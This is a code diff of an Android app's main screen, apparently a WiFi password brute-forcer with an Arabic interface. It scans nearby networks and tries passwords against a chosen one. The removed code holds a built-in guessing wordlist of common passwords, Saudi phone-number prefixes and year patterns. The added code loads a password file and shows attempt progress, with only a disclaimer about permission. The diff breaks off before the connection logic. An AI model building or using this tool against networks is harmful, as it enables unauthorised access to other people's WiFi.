@@ -6,12 +6,14 @@ import android.content.Context;
 import android.content.Intent;
 import android.content.IntentFilter;
 import android.content.pm.PackageManager;
+import android.database.Cursor;
 import android.graphics.Typeface;
 import android.graphics.drawable.GradientDrawable;
 import android.net.ConnectivityManager;
 import android.net.Network;
 import android.net.NetworkCapabilities;
 import android.net.NetworkRequest;
+import android.net.Uri;
 import android.net.wifi.ScanResult;
 import android.net.wifi.WifiConfiguration;
 import android.net.wifi.WifiManager;
@@ -20,20 +22,21 @@ import android.os.Build;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
-import android.text.InputType;
+import android.provider.OpenableColumns;
 import android.util.TypedValue;
 import android.view.Gravity;
 import android.view.View;
 import android.view.ViewGroup;
 import android.view.animation.AlphaAnimation;
 import android.view.animation.Animation;
-import android.widget.EditText;
-import android.widget.FrameLayout;
 import android.widget.LinearLayout;
 import android.widget.ProgressBar;
 import android.widget.ScrollView;
 import android.widget.TextView;
 
+import java.io.BufferedReader;
+import java.io.InputStream;
+import java.io.InputStreamReader;
 import java.util.ArrayList;
 import java.util.Collections;
 import java.util.List;
@@ -41,126 +44,46 @@ import java.util.List;
 public class MainActivity extends android.app.Activity {
 
     private static final int PERM_REQ = 100;
-    private static final int BG_DARK = 0xFF1A1A2E;
-    private static final int BG_CARD = 0xFF16213E;
-    private static final int BG_CARD_ALT = 0xFF1B3A4B;
+    private static final int FILE_PICK = 200;
+    private static final int BG_DARK = 0xFF0D0D0D;
+    private static final int BG_CARD = 0xFF1A1A1A;
     private static final int ACCENT = 0xFF00D4AA;
     private static final int TEXT_PRIMARY = 0xFFEEEEEE;
-    private static final int TEXT_DIM = 0xFF888888;
+    private static final int TEXT_DIM = 0xFF777777;
     private static final int RED = 0xFFFF4757;
     private static final int YELLOW = 0xFFFFD93D;
-    private static final int ORANGE = 0xFFFF9F43;
 
     private WifiManager wifiManager;
     private ConnectivityManager connManager;
     private Handler handler = new Handler(Looper.getMainLooper());
 
-    private LinearLayout networkListLayout;
-    private EditText passwordInput;
-    private TextView statusText;
-    private TextView bruteStatusText;
-    private TextView bruteProgressText;
-    private ProgressBar bruteProgressBar;
-    private View checkButton;
-    private TextView checkButtonText;
-    private View bruteButton;
-    private TextView bruteButtonText;
-    private View stopButton;
-    private ProgressBar progressBar;
-    private TextView selectedNetworkText;
-    private LinearLayout brutePanel;
     private String selectedSSID = null;
     private String selectedBSSID = null;
+    private String selectedEncryption = "";
+    private int selectedStrength = 0;
+    private int selectedChannel = 0;
+
+    private List<String> wordlist = new ArrayList<>();
+    private String wordlistFileName = "";
+
+    private LinearLayout networkListLayout;
+    private LinearLayout detailPanel;
+    private TextView ssidText, encText, strengthText, channelText;
+    private TextView checkTimeText;
+    private ProgressBar seekBar;
+    private TextView wordlistCountText, wordlistNameText;
+    private TextView currentPassText, progressCountText;
+    private View startButton, stopButton, loadFileButton, backButton;
+    private ScrollView passwordListScroll;
+    private LinearLayout passwordListLayout;
+    private LinearLayout progressPanel;
+    private TextView resultText;
 
     private ConnectivityManager.NetworkCallback activeCallback = null;
-    private volatile boolean bruteRunning = false;
-    private volatile boolean bruteStop = false;
-
-    // ─── WORDLIST ──────────────────────────────────────────────
-    private List<String> buildWordlist() {
-        List<String> list = new ArrayList<>();
-
-        // common passwords
-        String[] common = {
-            "12345678", "123456789", "1234567890", "00000000", "000000000",
-            "11111111", "22222222", "33333333", "44444444", "55555555",
-            "66666666", "77777777", "88888888", "99999999",
-            "11223344", "12341234", "12121212", "13131313", "14141414",
-            "87654321", "987654321", "9876543210", "0123456789",
-            "11112222", "11111112", "99999991",
-            "password", "password1", "Password1", "password123",
-            "abcdefgh", "abcd1234", "abc12345", "qwerty123", "qwertyui",
-            "iloveyou", "trustno1", "sunshine", "princess", "football",
-            "aa123456", "asd123456", "zxcvbnm1",
-            "wifi1234", "wifi12345", "wifipass", "internet",
-            "homewifi", "mywifi123", "admin123", "admin1234",
-            "1q2w3e4r", "1qaz2wsx", "q1w2e3r4",
-            // Arabic common
-            "bismillah", "alhamdulillah", "inshallah",
-            "mohammed", "muhammad", "ahmad1234",
-        };
-        for (String s : common) list.add(s);
-
-        // 8-digit numeric patterns: 05XXXXXXX Saudi phone prefixes
-        String[] prefixes = {"050", "053", "054", "055", "056", "057", "058", "059"};
-        for (String p : prefixes) {
-            // common endings
-            list.add(p + "00000");
-            list.add(p + "11111");
-            list.add(p + "12345");
-            list.add(p + "123456");
-            list.add(p + "000000");
-            list.add(p + "111111");
-            list.add(p + "999999");
-        }
-
-        // repeating 8-digit
-        for (int d = 0; d <= 9; d++) {
-            String s = "";
-            for (int i = 0; i < 8; i++) s += d;
-            if (!list.contains(s)) list.add(s);
-            String s9 = s + d;
-            if (!list.contains(s9)) list.add(s9);
-            String s10 = s9 + d;
-            if (!list.contains(s10)) list.add(s10);
-        }
-
-        // sequential patterns
-        for (int start = 0; start <= 2; start++) {
-            StringBuilder sb = new StringBuilder();
-            for (int i = 0; i < 8; i++) sb.append((start + i) % 10);
-            String s = sb.toString();
-            if (!list.contains(s)) list.add(s);
-        }
-
-        // year-based: 2020xxxx, 2021xxxx, 2022xxxx, 2023xxxx, 2024xxxx
-        for (int y = 2015; y <= 2026; y++) {
-            list.add(y + "0000");
-            list.add(y + "1234");
-            list.add(y + "2024");
-            list.add(y + "2025");
-            list.add(y + "" + y);
-        }
-
-        // double patterns
-        list.add("abcdabcd");
-        list.add("1234abcd");
-        list.add("abcd5678");
-        list.add("test1234");
-        list.add("pass1234");
-        list.add("passw0rd");
-        list.add("changeme");
-        list.add("welcome1");
-        list.add("letmein1");
-
-        // remove duplicates and < 8 chars
-        List<String> clean = new ArrayList<>();
-        java.util.Set<String> seen = new java.util.HashSet<>();
-        for (String s : list) {
-            if (s.length() >= 8 && seen.add(s)) clean.add(s);
-        }
-        return clean;
-    }
+    private volatile boolean running = false;
+    private volatile boolean stopRequested = false;
+    private long startTime = 0;
+    private int currentIndex = 0;
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
@@ -175,36 +98,21 @@ public class MainActivity extends android.app.Activity {
         List<String> perms = new ArrayList<>();
         perms.add(Manifest.permission.ACCESS_FINE_LOCATION);
         perms.add(Manifest.permission.ACCESS_COARSE_LOCATION);
-        if (Build.VERSION.SDK_INT >= 33) {
-            perms.add(Manifest.permission.NEARBY_WIFI_DEVICES);
-        }
-        boolean needRequest = false;
+        if (Build.VERSION.SDK_INT >= 33) perms.add(Manifest.permission.NEARBY_WIFI_DEVICES);
+        boolean need = false;
         for (String p : perms) {
-            if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED) {
-                needRequest = true;
-                break;
-            }
+            if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED) { need = true; break; }
         }
-        if (needRequest) {
-            requestPermissions(perms.toArray(new String[0]), PERM_REQ);
-        } else {
-            startScan();
-        }
+        if (need) requestPermissions(perms.toArray(new String[0]), PERM_REQ);
+        else startScan();
     }
 
     @Override
     public void onRequestPermissionsResult(int req, String[] perms, int[] results) {
         if (req == PERM_REQ) {
-            boolean granted = true;
-            for (int r : results) {
-                if (r != PackageManager.PERMISSION_GRANTED) { granted = false; break; }
-            }
-            if (granted) {
-                startScan();
-            } else {
-                statusText.setText("⚠ نحتاج صلاحية الموقع لمسح الشبكات");
-                statusText.setTextColor(YELLOW);
-            }
+            boolean ok = true;
+            for (int r : results) if (r != PackageManager.PERMISSION_GRANTED) { ok = false; break; }
+            if (ok) startScan();
         }
     }
 
@@ -217,615 +125,594 @@ public class MainActivity extends android.app.Activity {
 
         LinearLayout root = new LinearLayout(this);
         root.setOrientation(LinearLayout.VERTICAL);
-        int pad = dp(20);
-        root.setPadding(pad, dp(44), pad, pad);
+        int pad = dp(16);
+        root.setPadding(pad, dp(40), pad, pad);
 
-        // title
-        TextView title = new TextView(this);
-        title.setText("فاحص WiFi");
-        title.setTextSize(TypedValue.COMPLEX_UNIT_SP, 26);
-        title.setTextColor(TEXT_PRIMARY);
-        title.setTypeface(Typeface.DEFAULT_BOLD);
-        title.setGravity(Gravity.CENTER);
-        root.addView(title, matchWrap());
-
-        // subtitle
-        TextView sub = new TextView(this);
-        sub.setText("فحص يدوي أو تلقائي لكلمات المرور");
-        sub.setTextSize(TypedValue.COMPLEX_UNIT_SP, 13);
-        sub.setTextColor(TEXT_DIM);
-        sub.setGravity(Gravity.CENTER);
-        LinearLayout.LayoutParams subLp = matchWrap();
-        subLp.topMargin = dp(2);
-        subLp.bottomMargin = dp(16);
-        root.addView(sub, subLp);
-
-        // ── selected network ──
-        selectedNetworkText = new TextView(this);
-        selectedNetworkText.setText("اختر شبكة من القائمة ▼");
-        selectedNetworkText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
-        selectedNetworkText.setTextColor(TEXT_DIM);
-        selectedNetworkText.setGravity(Gravity.CENTER);
-        selectedNetworkText.setPadding(dp(14), dp(12), dp(14), dp(12));
-        selectedNetworkText.setBackground(makeRoundRect(BG_CARD, dp(10)));
-        LinearLayout.LayoutParams selLp = matchWrap();
-        selLp.bottomMargin = dp(10);
-        root.addView(selectedNetworkText, selLp);
-
-        // ── password input ──
-        passwordInput = new EditText(this);
-        passwordInput.setHint("كلمة المرور (للفحص اليدوي)");
-        passwordInput.setHintTextColor(0xFF555555);
-        passwordInput.setTextColor(TEXT_PRIMARY);
-        passwordInput.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
-        passwordInput.setInputType(InputType.TYPE_CLASS_TEXT | InputType.TYPE_TEXT_VARIATION_PASSWORD);
-        passwordInput.setPadding(dp(14), dp(12), dp(14), dp(12));
-        passwordInput.setBackground(makeRoundRect(BG_CARD, dp(10)));
-        passwordInput.setGravity(Gravity.RIGHT);
-        LinearLayout.LayoutParams passLp = matchWrap();
-        passLp.bottomMargin = dp(10);
-        root.addView(passwordInput, passLp);
-
-        // ── buttons row ──
-        LinearLayout btnRow = new LinearLayout(this);
-        btnRow.setOrientation(LinearLayout.HORIZONTAL);
-        btnRow.setGravity(Gravity.CENTER);
-
-        // manual check button
-        FrameLayout checkFrame = new FrameLayout(this);
-        checkFrame.setBackground(makeRoundRect(ACCENT, dp(10)));
-        checkFrame.setPadding(0, dp(12), 0, dp(12));
-        checkFrame.setClickable(true);
-        checkButton = checkFrame;
-
-        checkButtonText = new TextView(this);
-        checkButtonText.setText("فحص يدوي ✓");
-        checkButtonText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
-        checkButtonText.setTextColor(0xFF0F0F1A);
-        checkButtonText.setTypeface(Typeface.DEFAULT_BOLD);
-        checkButtonText.setGravity(Gravity.CENTER);
-        checkFrame.addView(checkButtonText, new FrameLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT, Gravity.CENTER));
-
-        progressBar = new ProgressBar(this);
-        progressBar.setVisibility(View.GONE);
-        checkFrame.addView(progressBar, new FrameLayout.LayoutParams(dp(24), dp(24), Gravity.CENTER));
-
-        checkFrame.setOnClickListener(v -> onCheckClicked());
-        LinearLayout.LayoutParams checkLp = lp(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f);
-        checkLp.rightMargin = dp(6);
-        btnRow.addView(checkFrame, checkLp);
-
-        // brute button
-        FrameLayout bruteFrame = new FrameLayout(this);
-        bruteFrame.setBackground(makeRoundRect(ORANGE, dp(10)));
-        bruteFrame.setPadding(0, dp(12), 0, dp(12));
-        bruteFrame.setClickable(true);
-        bruteButton = bruteFrame;
-
-        bruteButtonText = new TextView(this);
-        bruteButtonText.setText("فحص تلقائي ⚡");
-        bruteButtonText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
-        bruteButtonText.setTextColor(0xFF0F0F1A);
-        bruteButtonText.setTypeface(Typeface.DEFAULT_BOLD);
-        bruteButtonText.setGravity(Gravity.CENTER);
-        bruteFrame.addView(bruteButtonText, new FrameLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT, Gravity.CENTER));
-
-        bruteFrame.setOnClickListener(v -> onBruteClicked());
-        LinearLayout.LayoutParams bruteLp = lp(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f);
-        bruteLp.leftMargin = dp(6);
-        btnRow.addView(bruteFrame, bruteLp);
-
-        LinearLayout.LayoutParams rowLp = matchWrap();
-        rowLp.bottomMargin = dp(10);
-        root.addView(btnRow, rowLp);
-
-        // ── brute-force panel (hidden by default) ──
-        brutePanel = new LinearLayout(this);
-        brutePanel.setOrientation(LinearLayout.VERTICAL);
-        brutePanel.setBackground(makeRoundRect(BG_CARD, dp(10)));
-        brutePanel.setPadding(dp(14), dp(12), dp(14), dp(12));
-        brutePanel.setVisibility(View.GONE);
-
-        bruteStatusText = new TextView(this);
-        bruteStatusText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
-        bruteStatusText.setTextColor(ORANGE);
-        bruteStatusText.setGravity(Gravity.CENTER);
-        brutePanel.addView(bruteStatusText, matchWrap());
-
-        bruteProgressText = new TextView(this);
-        bruteProgressText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 12);
-        bruteProgressText.setTextColor(TEXT_DIM);
-        bruteProgressText.setGravity(Gravity.CENTER);
-        LinearLayout.LayoutParams bptLp = matchWrap();
-        bptLp.topMargin = dp(4);
-        brutePanel.addView(bruteProgressText, bptLp);
-
-        bruteProgressBar = new ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal);
-        bruteProgressBar.setMax(100);
-        bruteProgressBar.setProgress(0);
-        LinearLayout.LayoutParams barLp = matchWrap();
-        barLp.topMargin = dp(8);
-        brutePanel.addView(bruteProgressBar, barLp);
-
-        // stop button
-        TextView stopBtn = new TextView(this);
-        stopBtn.setText("⏹  إيقاف");
-        stopBtn.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
-        stopBtn.setTextColor(RED);
-        stopBtn.setGravity(Gravity.CENTER);
-        stopBtn.setPadding(0, dp(10), 0, dp(4));
-        stopBtn.setClickable(true);
-        stopBtn.setOnClickListener(v -> {
-            bruteStop = true;
-            bruteStatusText.setText("جاري الإيقاف...");
-        });
-        stopButton = stopBtn;
-        brutePanel.addView(stopBtn, matchWrap());
-
-        LinearLayout.LayoutParams panelLp = matchWrap();
-        panelLp.bottomMargin = dp(10);
-        root.addView(brutePanel, panelLp);
-
-        // ── status ──
-        statusText = new TextView(this);
-        statusText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
-        statusText.setTextColor(TEXT_DIM);
-        statusText.setGravity(Gravity.CENTER);
+        // ── NETWORK LIST SCREEN ──
+        TextView scanTitle = new TextView(this);
+        scanTitle.setText("اختر شبكة");
+        scanTitle.setTextSize(TypedValue.COMPLEX_UNIT_SP, 22);
+        scanTitle.setTextColor(TEXT_PRIMARY);
+        scanTitle.setTypeface(Typeface.DEFAULT_BOLD);
+        scanTitle.setGravity(Gravity.CENTER);
         LinearLayout.LayoutParams stLp = matchWrap();
         stLp.bottomMargin = dp(14);
-        root.addView(statusText, stLp);
+        root.addView(scanTitle, stLp);
 
-        // ── scan button ──
-        TextView scanBtn = new TextView(this);
-        scanBtn.setText("🔄  مسح الشبكات");
-        scanBtn.setTextSize(TypedValue.COMPLEX_UNIT_SP, 13);
-        scanBtn.setTextColor(ACCENT);
-        scanBtn.setGravity(Gravity.CENTER);
-        scanBtn.setPadding(0, dp(6), 0, dp(10));
-        scanBtn.setClickable(true);
-        scanBtn.setOnClickListener(v -> startScan());
-        root.addView(scanBtn, matchWrap());
-
-        // ── network list header ──
-        TextView listHeader = new TextView(this);
-        listHeader.setText("الشبكات المتاحة");
-        listHeader.setTextSize(TypedValue.COMPLEX_UNIT_SP, 12);
-        listHeader.setTextColor(TEXT_DIM);
-        LinearLayout.LayoutParams hdrLp = matchWrap();
-        hdrLp.bottomMargin = dp(6);
-        root.addView(listHeader, hdrLp);
-
-        // ── network list ──
         networkListLayout = new LinearLayout(this);
         networkListLayout.setOrientation(LinearLayout.VERTICAL);
         root.addView(networkListLayout, matchWrap());
 
-        // ── credit ──
+        // ── DETAIL SCREEN ──
+        detailPanel = new LinearLayout(this);
+        detailPanel.setOrientation(LinearLayout.VERTICAL);
+        detailPanel.setVisibility(View.GONE);
+
+        // back + title
+        LinearLayout topRow = new LinearLayout(this);
+        topRow.setOrientation(LinearLayout.HORIZONTAL);
+        topRow.setGravity(Gravity.CENTER_VERTICAL);
+
+        backButton = makeTextBtn("←", TEXT_PRIMARY, 22, v -> {
+            if (!running) {
+                detailPanel.setVisibility(View.GONE);
+                networkListLayout.setVisibility(View.VISIBLE);
+                // reset
+                wordlist.clear();
+                passwordListScroll.setVisibility(View.GONE);
+                wordlistNameText.setVisibility(View.GONE);
+                wordlistCountText.setVisibility(View.GONE);
+                startButton.setVisibility(View.GONE);
+                resultText.setVisibility(View.GONE);
+            }
+        });
+        backButton.setPadding(0, 0, dp(12), 0);
+        topRow.addView(backButton);
+
+        ssidText = new TextView(this);
+        ssidText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 22);
+        ssidText.setTextColor(TEXT_PRIMARY);
+        ssidText.setTypeface(Typeface.DEFAULT_BOLD);
+        topRow.addView(ssidText, lp(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+
+        detailPanel.addView(topRow, matchWrap());
+
+        // info lines
+        encText = addInfoLine(detailPanel, "🔐", "ENCRYPTION", dp(18));
+        strengthText = addInfoLine(detailPanel, "📶", "STRENGTH", dp(10));
+        channelText = addInfoLine(detailPanel, "🔧", "CHANNEL", dp(10));
+        checkTimeText = addInfoLine(detailPanel, "🛡", "Check time", dp(10));
+
+        // seek-style progress bar
+        seekBar = new ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal);
+        seekBar.setMax(100);
+        seekBar.setProgress(0);
+        LinearLayout.LayoutParams sbLp = matchWrap();
+        sbLp.topMargin = dp(14);
+        detailPanel.addView(seekBar, sbLp);
+
+        // disclaimer
+        TextView disc = new TextView(this);
+        disc.setText("تذكير // انا غير مسؤال عن استخدامك الخطاء\nاستخدمه على شبكات مسرحة لك اختراقها");
+        disc.setTextSize(TypedValue.COMPLEX_UNIT_SP, 13);
+        disc.setTextColor(TEXT_DIM);
+        disc.setGravity(Gravity.RIGHT);
+        disc.setPadding(dp(10), dp(10), dp(10), dp(10));
+        disc.setBackground(makeRoundRect(BG_CARD, dp(8)));
+        LinearLayout.LayoutParams dLp = matchWrap();
+        dLp.topMargin = dp(14);
+        detailPanel.addView(disc, dLp);
+
+        // load file button
+        loadFileButton = makeBtn("📂  تحميل ملف كلمات المرور", ACCENT, v -> pickFile());
+        LinearLayout.LayoutParams lfLp = matchWrap();
+        lfLp.topMargin = dp(14);
+        detailPanel.addView(loadFileButton, lfLp);
+
+        // file name
+        wordlistNameText = new TextView(this);
+        wordlistNameText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 12);
+        wordlistNameText.setTextColor(TEXT_DIM);
+        wordlistNameText.setGravity(Gravity.CENTER);
+        wordlistNameText.setVisibility(View.GONE);
+        LinearLayout.LayoutParams wnLp = matchWrap();
+        wnLp.topMargin = dp(4);
+        detailPanel.addView(wordlistNameText, wnLp);
+
+        // password list
+        passwordListScroll = new ScrollView(this);
+        passwordListScroll.setBackground(makeRoundRect(0xFF111111, dp(8)));
+        passwordListScroll.setVisibility(View.GONE);
+        LinearLayout.LayoutParams plLp = matchWrap();
+        plLp.topMargin = dp(10);
+        plLp.height = dp(260);
+
+        passwordListLayout = new LinearLayout(this);
+        passwordListLayout.setOrientation(LinearLayout.VERTICAL);
+        passwordListLayout.setPadding(dp(12), dp(8), dp(12), dp(8));
+        passwordListScroll.addView(passwordListLayout);
+        detailPanel.addView(passwordListScroll, plLp);
+
+        // count
+        wordlistCountText = new TextView(this);
+        wordlistCountText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 12);
+        wordlistCountText.setTextColor(ACCENT);
+        wordlistCountText.setGravity(Gravity.CENTER);
+        wordlistCountText.setVisibility(View.GONE);
+        LinearLayout.LayoutParams wcLp = matchWrap();
+        wcLp.topMargin = dp(6);
+        detailPanel.addView(wordlistCountText, wcLp);
+
+        // start button
+        startButton = makeBtn("▶  ابدأ الفحص", ACCENT, v -> startCheck());
+        startButton.setVisibility(View.GONE);
+        LinearLayout.LayoutParams sLp = matchWrap();
+        sLp.topMargin = dp(12);
+        detailPanel.addView(startButton, sLp);
+
+        // progress panel
+        progressPanel = new LinearLayout(this);
+        progressPanel.setOrientation(LinearLayout.VERTICAL);
+        progressPanel.setVisibility(View.GONE);
+
+        currentPassText = new TextView(this);
+        currentPassText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
+        currentPassText.setTextColor(YELLOW);
+        currentPassText.setGravity(Gravity.CENTER);
+        currentPassText.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+        LinearLayout.LayoutParams cpLp = matchWrap();
+        cpLp.topMargin = dp(10);
+        progressPanel.addView(currentPassText, cpLp);
+
+        progressCountText = new TextView(this);
+        progressCountText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 12);
+        progressCountText.setTextColor(TEXT_DIM);
+        progressCountText.setGravity(Gravity.CENTER);
+        LinearLayout.LayoutParams pcLp = matchWrap();
+        pcLp.topMargin = dp(4);
+        progressPanel.addView(progressCountText, pcLp);
+
+        detailPanel.addView(progressPanel, matchWrap());
+
+        // stop
+        stopButton = makeBtn("⏹  إيقاف", RED, v -> stopRequested = true);
+        stopButton.setVisibility(View.GONE);
+        LinearLayout.LayoutParams stpLp = matchWrap();
+        stpLp.topMargin = dp(10);
+        detailPanel.addView(stopButton, stpLp);
+
+        // result
+        resultText = new TextView(this);
+        resultText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 16);
+        resultText.setGravity(Gravity.CENTER);
+        resultText.setTypeface(Typeface.DEFAULT_BOLD);
+        resultText.setVisibility(View.GONE);
+        LinearLayout.LayoutParams rLp = matchWrap();
+        rLp.topMargin = dp(14);
+        detailPanel.addView(resultText, rLp);
+
+        // credit
         TextView credit = new TextView(this);
         credit.setText("@4.tyz");
         credit.setTextSize(TypedValue.COMPLEX_UNIT_SP, 11);
-        credit.setTextColor(0xFF444444);
+        credit.setTextColor(0xFF333333);
         credit.setGravity(Gravity.CENTER);
-        LinearLayout.LayoutParams credLp = matchWrap();
-        credLp.topMargin = dp(20);
-        root.addView(credit, credLp);
+        LinearLayout.LayoutParams crLp = matchWrap();
+        crLp.topMargin = dp(24);
+        detailPanel.addView(credit, crLp);
+
+        root.addView(detailPanel, matchWrap());
 
         scroll.addView(root, new ScrollView.LayoutParams(
                 ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT));
         setContentView(scroll);
     }
 
+    private TextView addInfoLine(LinearLayout parent, String icon, String label, int topMargin) {
+        TextView tv = new TextView(this);
+        tv.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
+        tv.setTextColor(TEXT_PRIMARY);
+        tv.setTypeface(Typeface.DEFAULT_BOLD);
+        tv.setText(icon + "  " + label + " :  —");
+        LinearLayout.LayoutParams lp = matchWrap();
+        lp.topMargin = topMargin;
+        parent.addView(tv, lp);
+        return tv;
+    }
+
+    private View makeBtn(String text, int color, View.OnClickListener listener) {
+        TextView btn = new TextView(this);
+        btn.setText(text);
+        btn.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
+        btn.setTextColor(0xFF0D0D0D);
+        btn.setTypeface(Typeface.DEFAULT_BOLD);
+        btn.setGravity(Gravity.CENTER);
+        btn.setPadding(dp(16), dp(13), dp(16), dp(13));
+        btn.setBackground(makeRoundRect(color, dp(10)));
+        btn.setClickable(true);
+        btn.setOnClickListener(listener);
+        return btn;
+    }
+
+    private View makeTextBtn(String text, int color, int size, View.OnClickListener listener) {
+        TextView tv = new TextView(this);
+        tv.setText(text);
+        tv.setTextSize(TypedValue.COMPLEX_UNIT_SP, size);
+        tv.setTextColor(color);
+        tv.setClickable(true);
+        tv.setOnClickListener(listener);
+        return tv;
+    }
+
     // ─── SCAN ──────────────────────────────────────────────────
 
     private void startScan() {
-        if (!wifiManager.isWifiEnabled()) {
-            statusText.setText("⚠ شغّل الواي فاي أولاً");
-            statusText.setTextColor(YELLOW);
-            return;
-        }
-        statusText.setText("جاري المسح...");
-        statusText.setTextColor(TEXT_DIM);
-
+        if (!wifiManager.isWifiEnabled()) return;
         registerReceiver(new BroadcastReceiver() {
             @Override
             public void onReceive(Context context, Intent intent) {
                 try { unregisterReceiver(this); } catch (Exception ignored) {}
-                displayResults();
+                displayNetworks();
             }
         }, new IntentFilter(WifiManager.SCAN_RESULTS_AVAILABLE_ACTION));
-
-        boolean started = wifiManager.startScan();
-        if (!started) {
-            handler.postDelayed(this::displayResults, 500);
-        }
+        if (!wifiManager.startScan()) handler.postDelayed(this::displayNetworks, 500);
     }
 
-    private void displayResults() {
+    private void displayNetworks() {
         List<ScanResult> results;
-        try {
-            results = wifiManager.getScanResults();
-        } catch (SecurityException e) {
-            statusText.setText("⚠ ما عندنا صلاحية");
-            statusText.setTextColor(RED);
-            return;
-        }
+        try { results = wifiManager.getScanResults(); } catch (SecurityException e) { return; }
 
         java.util.Map<String, ScanResult> best = new java.util.LinkedHashMap<>();
         for (ScanResult r : results) {
-            String ssid = r.SSID;
-            if (ssid == null || ssid.isEmpty()) continue;
-            ScanResult existing = best.get(ssid);
-            if (existing == null || r.level > existing.level) {
-                best.put(ssid, r);
-            }
+            if (r.SSID == null || r.SSID.isEmpty()) continue;
+            ScanResult ex = best.get(r.SSID);
+            if (ex == null || r.level > ex.level) best.put(r.SSID, r);
         }
         List<ScanResult> filtered = new ArrayList<>(best.values());
         Collections.sort(filtered, (a, b) -> b.level - a.level);
 
         networkListLayout.removeAllViews();
-
-        if (filtered.isEmpty()) {
-            statusText.setText("ما لقيت شبكات — جرب ثاني");
-            statusText.setTextColor(TEXT_DIM);
-            return;
-        }
-
-        statusText.setText(filtered.size() + " شبكة");
-        statusText.setTextColor(ACCENT);
-
-        for (ScanResult r : filtered) {
-            addNetworkItem(r);
-        }
+        for (ScanResult r : filtered) addNetworkItem(r);
     }
 
     private void addNetworkItem(ScanResult result) {
         LinearLayout row = new LinearLayout(this);
         row.setOrientation(LinearLayout.HORIZONTAL);
         row.setGravity(Gravity.CENTER_VERTICAL);
-        row.setPadding(dp(12), dp(10), dp(12), dp(10));
-
-        boolean isSelected = result.SSID.equals(selectedSSID);
-        row.setBackground(makeRoundRect(isSelected ? BG_CARD_ALT : BG_CARD, dp(8)));
+        row.setPadding(dp(14), dp(14), dp(14), dp(14));
+        row.setBackground(makeRoundRect(BG_CARD, dp(8)));
         row.setClickable(true);
 
-        // signal strength bar
         int bars = WifiManager.calculateSignalLevel(result.level, 5);
-        TextView signal = new TextView(this);
-        String barStr = "";
-        for (int i = 0; i < 4; i++) barStr += (i < bars) ? "▰" : "▱";
-        signal.setText(barStr);
-        signal.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
-        signal.setTextColor(bars >= 3 ? ACCENT : bars >= 2 ? YELLOW : RED);
-        LinearLayout.LayoutParams sigLp = lp(ViewGroup.LayoutParams.WRAP_CONTENT, ViewGroup.LayoutParams.WRAP_CONTENT);
-        sigLp.rightMargin = dp(10);
-        row.addView(signal, sigLp);
+        TextView sig = new TextView(this);
+        String b = "";
+        for (int i = 0; i < 4; i++) b += (i < bars) ? "▰" : "▱";
+        sig.setText(b);
+        sig.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
+        sig.setTextColor(bars >= 3 ? ACCENT : bars >= 2 ? YELLOW : RED);
+        LinearLayout.LayoutParams sLp = lp(ViewGroup.LayoutParams.WRAP_CONTENT, ViewGroup.LayoutParams.WRAP_CONTENT);
+        sLp.rightMargin = dp(10);
+        row.addView(sig, sLp);
 
-        // info
         LinearLayout info = new LinearLayout(this);
         info.setOrientation(LinearLayout.VERTICAL);
 
         TextView name = new TextView(this);
         name.setText(result.SSID);
-        name.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
-        name.setTextColor(isSelected ? ACCENT : TEXT_PRIMARY);
+        name.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
+        name.setTextColor(TEXT_PRIMARY);
         name.setTypeface(Typeface.DEFAULT_BOLD);
         info.addView(name);
 
-        TextView detail = new TextView(this);
-        detail.setText(getSecurityType(result) + "  •  " + result.level + " dBm");
-        detail.setTextSize(TypedValue.COMPLEX_UNIT_SP, 11);
-        detail.setTextColor(TEXT_DIM);
-        info.addView(detail);
+        TextView det = new TextView(this);
+        det.setText(getSecurity(result) + "  •  " + result.level + " dBm  •  CH " + getChannel(result));
+        det.setTextSize(TypedValue.COMPLEX_UNIT_SP, 11);
+        det.setTextColor(TEXT_DIM);
+        info.addView(det);
 
         row.addView(info, lp(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
 
-        if (isSelected) {
-            TextView check = new TextView(this);
-            check.setText("✓");
-            check.setTextSize(TypedValue.COMPLEX_UNIT_SP, 18);
-            check.setTextColor(ACCENT);
-            row.addView(check);
-        }
+        TextView arrow = new TextView(this);
+        arrow.setText("›");
+        arrow.setTextSize(TypedValue.COMPLEX_UNIT_SP, 20);
+        arrow.setTextColor(TEXT_DIM);
+        row.addView(arrow);
 
-        row.setOnClickListener(v -> {
-            selectedSSID = result.SSID;
-            selectedBSSID = result.BSSID;
-            selectedNetworkText.setText("🔗  " + result.SSID);
-            selectedNetworkText.setTextColor(ACCENT);
-            displayResults();
-        });
+        row.setOnClickListener(v -> selectNetwork(result));
 
-        LinearLayout.LayoutParams rowLp = matchWrap();
-        rowLp.bottomMargin = dp(5);
